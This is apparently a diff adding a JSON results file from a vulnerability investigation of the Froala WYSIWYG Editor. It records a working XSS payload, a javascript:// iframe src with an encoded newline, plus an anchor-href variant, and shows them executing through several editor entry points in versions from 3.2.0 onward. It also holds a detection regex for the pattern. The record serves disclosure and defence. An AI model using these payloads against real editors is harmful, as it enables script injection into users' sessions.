@@ -1,0 +1,73 @@
+{
+  "generated": "2026-11-28",
+  "scope": "Froala WYSIWYG Editor, stock builds installed from npm, local isolated harness",
+  "environment": {
+    "os": "Microsoft Windows 11 Enterprise 10.0.26300 x64",
+    "browser": "Chromium 158.0.0.0",
+    "second_browser": "Firefox not available, not tested",
+    "node": "v26.13.1",
+    "froala": "5.6.0 (js/froala_editor.pkgd.min.js and js/froala_editor.min.js)",
+    "dompurify": "3.5.0",
+    "froala_options": { "htmlExecuteScripts": false, "htmlAllowedTags": "default", "htmlAllowedAttrs": "default" }
+  },
+  "payload": "<iframe src=\"javascript://%0aparent.__poc=1\"></iframe>",
+  "dompurify_matrix": {
+    "pkgd_explicit_set": { "dpVersion": "3.5.0", "dpIsOpt": true, "sanitizeCallsDuringHtmlSet": 2, "sanitizeCallsDuringInit": 1, "marker": 1, "iframeSrc": "javascript://%0aparent.__poc=1" },
+    "pkgd_global_set": { "dpVersion": "3.5.0", "dpIsOpt": true, "sanitizeCallsDuringHtmlSet": 2, "sanitizeCallsDuringInit": 1, "marker": 1, "iframeSrc": "javascript://%0aparent.__poc=1" },
+    "pkgd_no_dp_set": { "dpLoaded": false, "marker": 1, "iframeSrc": "javascript://%0aparent.__poc=1" },
+    "core_global_set": { "dpVersion": "3.5.0", "dpIsOpt": true, "sanitizeCallsDuringHtmlSet": 2, "sanitizeCallsDuringInit": 1, "marker": 1 },
+    "core_explicit_set": { "dpVersion": "3.5.0", "dpIsOpt": true, "sanitizeCallsDuringHtmlSet": 2, "sanitizeCallsDuringInit": 1, "marker": 1 },
+    "sanitize_inputs": [
+      "",
+      "javascript://%0aparent.__poc=1",
+      "<iframe src=\"javascript%3A//%0aparent.__poc=1\"></iframe>"
+    ],
+    "allow_unknown_protocols": true
+  },
+  "entry_points": {
+    "html_set": { "executed": true, "marker": 1 },
+    "code_view_paste": { "executed": true, "marker": 1, "node": "textarea.fr-code", "htmlGet": "<p><iframe src=\"javascript://%0aparent.__poc=1\"></iframe></p>" },
+    "textarea_prefilled_init": { "executed": true, "marker": 1, "markerBeforeInit": null },
+    "html_insert": { "executed": false, "marker": null, "iframeSrc": "javascript%3A//%0aparent.__poc=1" },
+    "div_prefilled_init": { "executed": true, "marker": 1, "attributable_to_froala": false, "reason": "control page without Froala also executed during HTML parsing" }
+  },
+  "version_sweep": {
+    "build": "pkgd, dp none, entry set",
+    "all_executed": ["3.2.0", "3.2.7", "4.0.0", "4.0.1", "4.0.2", "4.0.3", "4.1.0", "4.2.0", "4.3.0", "4.3.1", "4.5.2", "4.6.0", "5.6.0"],
+    "restore_literal_present": ["3.2.0", "3.2.7", "4.0.0", "4.0.3", "4.1.0", "5.6.0"],
+    "earliest_tested": "3.1.1",
+    "earliest_affected": "3.2.0",
+    "not_affected": ["3.1.1"],
+    "note": "All tested releases from 3.2.0 onward set the marker and preserved the javascript: iframe src; 3.1.1 did not."
+  },
+  "git_history": {
+    "introducing_commit": "1e995e375f3482387a31986e6f1eaf9418fe516c",
+    "commit_date": "2020-07-21",
+    "commit_subject": "CLRF issues",
+    "first_tag": "v3.2.0",
+    "describe_contains": "v3.2.0~1",
+    "commits_changing_literal_count": 1,
+    "removed_since": false
+  },
+  "non_iframe": {
+    "payload": "<a href=\"javascript://%0aparent.__poc_link=1\">click</a>",
+    "htmlGet_href": "javascript://%0aparent.__poc_link=1",
+    "rendered_click_marker": 1,
+    "conclusion": "restoration is not iframe-specific; removing iframe alone is incomplete"
+  },
+  "controls": {
+    "innerHTML_without_froala": { "marker": 1, "markerSync": null, "note": "browser-native execution, not Froala" }
+  },
+  "poc_html": {
+    "dp_off": { "dompurify": "undefined", "marker": 1, "iframeSrc": "javascript://%0aparent.__poc=1" },
+    "dp_on": { "dompurify": "present 3.5.0", "marker": 1, "dpRef": true, "iframeSrc": "javascript://%0aparent.__poc=1" }
+  },
+  "detection_regex": {
+    "pattern": "javascript(?:%3a|:)\\/\\/[^\\s\"'<>]*%(?:0a|0d|e2%80%a8|e2%80%a9)",
+    "flags": "i",
+    "positives": 13,
+    "negatives": 7,
+    "pass": 20,
+    "fail": 0
+  }
+}
